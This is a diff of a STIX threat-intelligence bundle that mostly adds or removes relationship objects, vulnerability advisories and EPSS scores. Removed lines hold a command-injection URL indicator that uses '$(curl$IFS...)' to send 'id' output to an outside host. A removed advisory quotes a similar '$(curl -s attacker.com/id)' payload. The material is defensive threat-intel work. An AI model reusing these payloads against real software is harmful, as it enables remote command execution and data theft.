@@ -1,6 +1,6 @@
 {
   "type": "bundle",
-  "id": "bundle--9e0d7365-8839-509a-975e-b574fac8a55a",
+  "id": "bundle--4d7b1dd8-e6e9-5c96-8686-371e447f278b",
   "objects": [
     {
       "type": "attack-pattern",
@@ -8123,19 +8123,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--f7e8b78c-b777-5c13-b115-24a498fe46ab",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:26:29.000Z",
-      "modified": "2026-11-02T13:26:29.000Z",
-      "name": "url: http://attacker.example/$(curl$IFS-s$IFSsaldirgan.com/$(id|base64))",
-      "description": "Malicious URL payload demonstrating command substitution via IFS and base64 encoding.",
-      "pattern": "[url:value = 'http://attacker.example/$(curl$IFS-s$IFSsaldirgan.com/$(id|base64))']",
-      "pattern_type": "stix",
-      "valid_from": "2026-11-02T13:26:29.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--f8d6e679-0b40-5cd3-8e27-52301d8a25e1",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-05T13:28:55.000Z",
@@ -15926,6 +15913,17 @@
       "relationship_type": "has",
       "source_ref": "software--dca4de2c-c0d9-53c5-8c6d-0e13fde3cc4a",
       "target_ref": "vulnerability--61155781-d4fc-578d-b7fd-f32b4bc7a733"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--09739863-9373-5a04-9fac-96faf364f4fb",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:54.000Z",
+      "modified": "2026-12-02T13:40:54.000Z",
+      "relationship_type": "uses",
+      "source_ref": "report--e7071c99-1978-5faa-9de0-d663960ecbc0",
+      "target_ref": "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19"
     },
     {
       "type": "relationship",
@@ -23978,6 +23976,17 @@
       "relationship_type": "has",
       "source_ref": "software--c878b369-849e-527c-aaf6-109b09a35755",
       "target_ref": "vulnerability--fb654e20-5bdc-5e7f-a96f-ae8aa4695616"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--147298fb-2d81-58b6-89c1-e1271ac72d6a",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:16.000Z",
+      "modified": "2026-12-02T13:40:16.000Z",
+      "relationship_type": "uses",
+      "source_ref": "report--b490e021-4c8f-5fb6-9db8-b304676709c7",
+      "target_ref": "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19"
     },
     {
       "type": "relationship",
@@ -45696,17 +45705,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--32265b73-be41-5d2e-b8d1-8a486133a7cb",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:38:07.000Z",
-      "modified": "2026-11-02T21:52:50.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--6f09ae1c-1782-5c14-9bb0-366157ea2b07",
-      "target_ref": "attack-pattern--e6e63efe-42b5-57bd-b4b7-a8415ab979eb"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--323614c5-6f84-55aa-87e6-3fd9a28f7915",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-23T21:19:30.000Z",
@@ -60139,6 +60137,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--471c6016-49f0-53e0-9567-4df6ad265902",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--f939d93b-8634-599a-b2c8-2391d87b057d",
+      "target_ref": "vulnerability--a0217e3a-50cd-593c-973c-96841a8df754"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--471d955d-4951-5e75-9ac4-69d58bee8885",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -62918,6 +62927,17 @@
       "relationship_type": "has",
       "source_ref": "software--7762fe7d-e246-5293-b472-2336f8d84f04",
       "target_ref": "vulnerability--27625800-951d-5e76-a26a-3c4351cde053"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--4ae8519b-62a5-540a-9cdb-d67a79ea23ca",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--63ca6728-ecf4-5eec-bc61-e8dcbf46c44c",
+      "target_ref": "vulnerability--7eb56436-fb68-55c9-a583-d1a5e7f3476f"
     },
     {
       "type": "relationship",
@@ -66207,6 +66227,17 @@
       "relationship_type": "has",
       "source_ref": "software--3df067d5-69d2-5560-af57-25d51cf2774c",
       "target_ref": "vulnerability--16cf7e68-8dce-55e2-a814-11fd53f0d491"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--4f77b777-507b-5763-a1c9-189ca04afbde",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--2bb2d1b6-200d-5cef-b344-fd070d77a04a",
+      "target_ref": "vulnerability--45a9bd8d-2229-5686-b9f6-95329fb17652"
     },
     {
       "type": "relationship",
@@ -73438,6 +73469,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--5941fa33-d2cb-538c-9fdf-614a1f2661a8",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--c27993e7-59bf-5fe1-a852-e32782323991",
+      "target_ref": "vulnerability--f967e187-cfc2-5817-a5ef-79ac822ad382"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--5943be77-973a-55bc-ae57-6585049588c2",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -80342,17 +80384,6 @@
       "relationship_type": "uses",
       "source_ref": "report--b5c426d4-0789-503b-9059-3ea187a76958",
       "target_ref": "indicator--b839118c-1745-5f19-b3fe-cd16726be641"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--62e60fd4-8a39-5bf2-99a1-2b14d9eaa772",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:26:29.000Z",
-      "modified": "2026-11-02T13:26:29.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--2423ebf2-093e-5530-8163-c4f1309cae54",
-      "target_ref": "indicator--f7e8b78c-b777-5c13-b115-24a498fe46ab"
     },
     {
       "type": "relationship",
@@ -88772,17 +88803,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--6e43ca31-45d9-5eb2-ae27-78e28c413e30",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--422a7661-5a25-5c4f-8860-74e7a90d96a9",
-      "target_ref": "vulnerability--336a9af3-c516-56c1-9ec9-c24870aa9cc3"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--6e44d2d4-e616-5f93-b076-ecd7f1ca2e16",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -95515,6 +95535,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--77625690-52b0-5d66-a2b4-b8df90ac6254",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--fda99de2-d856-5605-8f06-9b93dc8ca933",
+      "target_ref": "vulnerability--be307736-1013-5f52-844b-59a26f3c76e4"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--77627089-62bf-5d3b-9c64-63c7b821a4cb",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -95731,6 +95762,17 @@
       "relationship_type": "uses",
       "source_ref": "report--ff8dd4a2-7dd7-555e-aefb-1008ae07925d",
       "target_ref": "indicator--dfd366bc-fa82-5d81-bf44-94c3c30c4481"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--77c57279-9592-5cb5-bd5b-5fd84b098535",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:39:51.000Z",
+      "modified": "2026-12-02T13:39:51.000Z",
+      "relationship_type": "uses",
+      "source_ref": "report--9c980cf3-323f-56ab-97c8-1978bcf6e16c",
+      "target_ref": "attack-pattern--0430c6d1-8cfb-5747-9d15-4549f2ef9669"
     },
     {
       "type": "relationship",
@@ -97975,6 +98017,17 @@
       "relationship_type": "has",
       "source_ref": "software--7a23e79a-9953-51c6-a503-fb5df27cab4f",
       "target_ref": "vulnerability--f11aca40-f84d-56b7-965b-c70fd555f1c0"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--7ac044de-7458-57c7-af46-d276e52feed2",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--d94411dd-7627-5d44-be50-aceaefc5a691",
+      "target_ref": "vulnerability--12db1b63-9159-51fd-a66d-8cfdf3f11d37"
     },
     {
       "type": "relationship",
@@ -105327,6 +105380,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--847e1187-4e32-5ee0-85f3-e9ba689e2083",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--2477ba0c-927d-5943-ba44-1bf7becef389",
+      "target_ref": "vulnerability--a20b1eeb-e4ff-5b2b-935c-7eeb3b9b01fb"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--84846710-f783-5502-8cd8-27bcfa4e3001",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -106878,6 +106942,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--868d71e5-49ff-5b8e-938f-3be2b1915ab1",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:09.000Z",
+      "modified": "2026-12-02T13:40:09.000Z",
+      "relationship_type": "uses",
+      "source_ref": "report--435bbf8b-5247-59df-8b02-1836ac2e336d",
+      "target_ref": "attack-pattern--15983b63-d99e-55d9-9324-bf68f3de5563"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--868f6580-a041-55ad-ad9f-ed79891739f2",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-05T13:43:09.000Z",
@@ -107182,6 +107257,17 @@
       "relationship_type": "has",
       "source_ref": "software--397d1814-0f46-5464-a22a-13278191a9d8",
       "target_ref": "vulnerability--7a32e328-b64e-5b82-ad27-9afbd965b7c1"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--86f79511-c8eb-550e-b9bd-23e90bb1f9fa",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--a0c214f3-fea5-5791-9cef-e0886908116d",
+      "target_ref": "vulnerability--394a7405-19ce-5ded-aefc-e392b8fbcbaf"
     },
     {
       "type": "relationship",
@@ -113837,6 +113923,17 @@
       "relationship_type": "uses",
       "source_ref": "report--ccc2ad68-9007-546e-b77c-edb69744b9a2",
       "target_ref": "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--9093a3e7-83ac-529b-b760-0d3f2847cec4",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--5dcc54be-7dff-57a0-9c83-9321fb14e2ed",
+      "target_ref": "vulnerability--a0217e3a-50cd-593c-973c-96841a8df754"
     },
     {
       "type": "relationship",
@@ -126117,17 +126214,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--a233c2fc-3fe1-5a22-a500-74e680fcf512",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:26:29.000Z",
-      "modified": "2026-11-02T13:26:29.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--2423ebf2-093e-5530-8163-c4f1309cae54",
-      "target_ref": "attack-pattern--7013871c-d448-55a4-81ed-cffcce61c4ef"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--a236592c-4deb-532a-9c65-640e4f4e6c28",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -128504,6 +128590,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--a544b811-8c8e-5ef8-ba6a-1588267de8df",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--ea0763a7-154f-5f41-a30e-8b67694f989c",
+      "target_ref": "vulnerability--d958f9d3-4fbe-5075-aa9b-5446ed672f33"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--a5464c6f-74a5-56a0-a0bf-343b371bd91b",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -128731,6 +128828,17 @@
       "relationship_type": "has",
       "source_ref": "software--8355fde6-df2c-50b4-9405-1db5360c9c52",
       "target_ref": "vulnerability--9eea9c8a-767d-578d-8eae-23db3afb967a"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--a591d7e4-ca7c-58fc-b46b-2500b3ffaa19",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--e5e237e7-bfb9-5fc8-9ee2-a26325eb11c4",
+      "target_ref": "vulnerability--3bbbab7a-6270-567a-9022-c64cede8471b"
     },
     {
       "type": "relationship",
@@ -132695,6 +132803,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--aab393c2-6f6f-5245-8e17-7f292d806355",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--b29a6e7e-2f78-593c-ba77-8420d4309cc2",
+      "target_ref": "vulnerability--be307736-1013-5f52-844b-59a26f3c76e4"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--aab72ce3-3441-5757-9ca1-3e084753d47e",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -134341,6 +134460,17 @@
       "relationship_type": "has",
       "source_ref": "software--32cb4c79-ec69-5d7f-b8dc-c0f5d0472fbf",
       "target_ref": "vulnerability--f24b5aea-9f45-53a1-9aff-b57f9ca63843"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--acd5b9ea-a729-5073-8239-8fa22b1c377a",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--f5a8fab9-6d17-566e-9a78-fe641e28eada",
+      "target_ref": "vulnerability--ac5d792d-1143-5220-bd6e-35dae075631d"
     },
     {
       "type": "relationship",
@@ -140083,6 +140213,17 @@
       "relationship_type": "uses",
       "source_ref": "report--176b9d15-0a86-5bc1-95df-aa83d8a952be",
       "target_ref": "attack-pattern--3866e24b-251c-5409-b390-26f7184d1897"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--b48fa727-bdc3-56b3-8342-4458a1867de3",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--b9f33861-a237-54c4-b1e8-8aead0798c6b",
+      "target_ref": "vulnerability--a0217e3a-50cd-593c-973c-96841a8df754"
     },
     {
       "type": "relationship",
@@ -148337,17 +148478,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--c06e0745-41ea-5317-95c7-86f3d0a9c807",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--422a7661-5a25-5c4f-8860-74e7a90d96a9",
-      "target_ref": "vulnerability--5f7ce696-6637-5e0d-ab05-9afa26718eed"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--c06ed976-ae26-548b-a666-2c0b13fbdc6f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-18T20:32:20.000Z",
@@ -149312,6 +149442,17 @@
       "relationship_type": "has",
       "source_ref": "software--02091b8b-3d48-54f2-b361-0d74a2675a99",
       "target_ref": "vulnerability--0ccc146c-6db5-5174-b54e-15d17ab55c46"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--c195cf06-4c29-5cb2-a591-48da34dcb604",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--d256a349-8e32-53b0-8c39-2e57a5129b96",
+      "target_ref": "vulnerability--d55c1cda-5fd1-527a-96de-0bbeaaa037e5"
     },
     {
       "type": "relationship",
@@ -155091,6 +155232,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--c9892a0d-fb05-5aa3-81ec-8623ded5fbbd",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--fda99de2-d856-5605-8f06-9b93dc8ca933",
+      "target_ref": "vulnerability--f967e187-cfc2-5817-a5ef-79ac822ad382"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--c9938e41-74a5-5f71-8d92-afc285d0d425",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -159773,17 +159925,6 @@
       "relationship_type": "has",
       "source_ref": "software--10d5fe65-0fe6-5da5-8b9e-f86e108b3bb1",
       "target_ref": "vulnerability--ac5839ba-8c34-5308-9ee5-55875c7f9bcf"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--d00bd813-5b74-5db3-b7ee-09db07dded56",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--9d42b2f8-113b-5178-bb15-ccf3fef1cb25",
-      "target_ref": "vulnerability--d195a5f9-05a7-5c59-97db-961099052f23"
     },
     {
       "type": "relationship",
@@ -187453,6 +187594,17 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
+      "id": "relationship--f7b3a3fa-62ee-5d70-b679-9c405e73ff36",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2025-01-01T00:00:00.000Z",
+      "modified": "2025-01-01T00:00:00.000Z",
+      "relationship_type": "has",
+      "source_ref": "software--8f844679-755f-5b2e-9846-978931b3817e",
+      "target_ref": "vulnerability--8af8a1ba-0328-5f04-b13e-3076fc956c3e"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
       "id": "relationship--f7c0ba25-03e4-5d31-a7c3-f8fc8703025d",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -202685,6 +202837,50 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--0bf9992e-6997-5f81-b11a-02069f93b634",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:31.000Z",
+      "modified": "2026-12-02T13:40:31.000Z",
+      "name": "iHomefinder Optima Express: Reflected cross-site scripting (CVE-2026-129002)",
+      "description": "## Overview\n\nThe Optima Express WordPress plugin (by iHomefinder, Inc.) contains a reflected cross-site scripting (XSS) vulnerability. An attacker can leverage this flaw to inject malicious scripts into web pages generated by the plugin, which are then executed in the context of a victim's browser. This issue affects all versions from n/a through 9.0.2.\n\n## Impact\n\nSuccessful exploitation allows for reflected XSS, enabling attackers to execute arbitrary scripts in the context of an unsuspecting user's session. This could lead to session hijacking, unauthorized actions on behalf of the user, or further client-side exploitation.\n\n## Recommendation\n\n- Update the Optima Express WordPress plugin to version 9.0.3 or later immediately to mitigate the vulnerability.",
+      "published": "2026-12-02T13:40:31.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--a0c214f3-fea5-5791-9cef-e0886908116d",
+        "vulnerability--394a7405-19ce-5ded-aefc-e392b8fbcbaf"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-optima-express-xss-cve-2026-129002",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129002/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-129002"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-129002"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-optima-express-xss-cve-2026-129002",
+      "x_craftedsignal_event_id": "brief-2026-12-02-optima-express-xss-cve-2026-129002",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-optima-express-xss-cve-2026-129002/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:31.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 7.1,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--0c015a96-ce9e-50fe-85ff-b64c0eedf639",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-12-01T10:32:35.000Z",
@@ -204919,6 +205115,7 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 8.8,
+      "x_craftedsignal_epss_max": 0.01363,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -206701,6 +206898,7 @@
         "status": "unknown"
       },
       "x_craftedsignal_cvss_max": 7.5,
+      "x_craftedsignal_epss_max": 0.02029,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -214956,6 +215154,7 @@
       "x_craftedsignal_exploitation_evidence": {
         "status": "unknown"
       },
+      "x_craftedsignal_epss_max": 0.01387,
       "x_craftedsignal_kev_status": "false"
     },
     {
@@ -219042,6 +219241,54 @@
     {
       "type": "report",
       "spec_version": "2.1",
+      "id": "report--1ff73251-5a45-52dc-a238-10adc4eb86cb",
+      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+      "created": "2026-12-02T13:40:48.000Z",
+      "modified": "2026-12-02T13:40:48.000Z",
+      "name": "JetBrains Kotlin: Path traversal vulnerability (CVE-2026-135284)",
+      "description": "## Overview\n\nJetBrains Kotlin versions prior to 2.5.0 are vulnerable to a path traversal issue involving the processing of Kotlin Multiplatform dependency metadata. An attacker capable of influencing the metadata retrieved or processed during build tasks could leverage this flaw to perform unauthorized file operations on the filesystem.\n\n## Impact\n\nSuccessful exploitation could allow an attacker to write or overwrite arbitrary files on the system where the build process is running. This may lead to further system compromise, such as code execution or modification of build artifacts, depending on the environment and privileges of the build agent or developer workstation.\n\n## Recommendation\n\nUpgrade the JetBrains Kotlin environment to version 2.5.0 or later to remediate this vulnerability.",
+      "published": "2026-12-02T13:40:48.000Z",
+      "object_refs": [
+        "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
+        "software--d256a349-8e32-53b0-8c39-2e57a5129b96",
+        "vulnerability--d55c1cda-5fd1-527a-96de-0bbeaaa037e5"
+      ],
+      "external_references": [
+        {
+          "source_name": "craftedsignal",
+          "external_id": "brief-2026-12-02-jetbrains-kotlin-path-traversal-cve-2026-135284",
+          "url": "https://feed.craftedsignal.io/briefs/2026-12-jetbrains-kotlin-path-traversal-cve-2026-135284/"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://cveawg.mitre.org/api/cve/CVE-2026-135284"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-135284"
+        },
+        {
+          "source_name": "reference",
+          "url": "https://www.jetbrains.com/privacy-security/issues-fixed/"
+        }
+      ],
+      "confidence": 80,
+      "x_craftedsignal_brief_id": "brief-2026-12-02-jetbrains-kotlin-path-traversal-cve-2026-135284",
+      "x_craftedsignal_event_id": "brief-2026-12-02-jetbrains-kotlin-path-traversal-cve-2026-135284",
+      "x_craftedsignal_revision": 1,
+      "x_craftedsignal_canonical_url": "https://feed.craftedsignal.io/briefs/2026-12-jetbrains-kotlin-path-traversal-cve-2026-135284/",
+      "x_craftedsignal_activity_at": "2026-12-02T13:40:48.000Z",
+      "x_craftedsignal_severity": "high",
+      "x_craftedsignal_type": "advisory",
+      "x_craftedsignal_exploitation_evidence": {
+        "status": "unknown"
+      },
+      "x_craftedsignal_cvss_max": 8.1,
+      "x_craftedsignal_kev_status": "false"
+    },
+    {
+      "type": "report",
+      "spec_version": "2.1",
       "id": "report--1fff3251-8bd1-5868-b861-2b6a2436c83c",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-11-27T17:23:23.000Z",
@@ -222364,63 +222611,6 @@
     {
       "type": "report",
       "spec_version": "2.1",
-      "id": "report--2423ebf2-093e-5530-8163-c4f1309cae54",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-11-02T13:26:29.000Z",
-      "modified": "2026-11-02T13:26:29.000Z",
-      "name": "Topluyo Desktop for Linux OS Command Injection (CVE-2026-115904)",
-      "description": "## Overview\nTopluyo Desktop for Linux contains an OS Command Injection vulnerability (CVE-2026-115904) in the `openExternalLinks()` function within `utils.js`. The application improperly neutralizes user-supplied URLs before passing them to the `child_process.exec()` function, which executes commands via `/bin/sh -c`. Attackers can trigger arbitrary code execution by crafting a malicious URL containing shell meta-characters. The vulnerability was patched in version 2026.9.2410.\n\n## Attack Chain\n1. Attacker crafts a URL string containing command substitution syntax, such as `$(curl -s attacker.com/id)`.\n2. Attacker hosts or delivers the malicious link to a target user via the application interface (e.g., chat, notification, or link preview).\n3. The target user interacts with the link (clicks).\n4. The `openExternalLinks()` function receives the URL.\n5. The application invokes `child_process.exec(\"xdg-open [malicious_url]\")`.\n6. The system shell interprets the command substitution inside the URL parameter before executing `xdg-open`.\n7. Arbitrary commands execute in the context of the user running the Topluyo Desktop application.\n\n## Impact\nSuccessful exploitation leads to full remote code execution in the context of the current desktop user. Impact includes arbitrary file access, credential theft, persistence installation (e.g., modifying `~/.bashrc` or `autostart`), and the establishment of reverse shells.\n\n## Recommendation\n- Upgrade Topluyo Desktop for 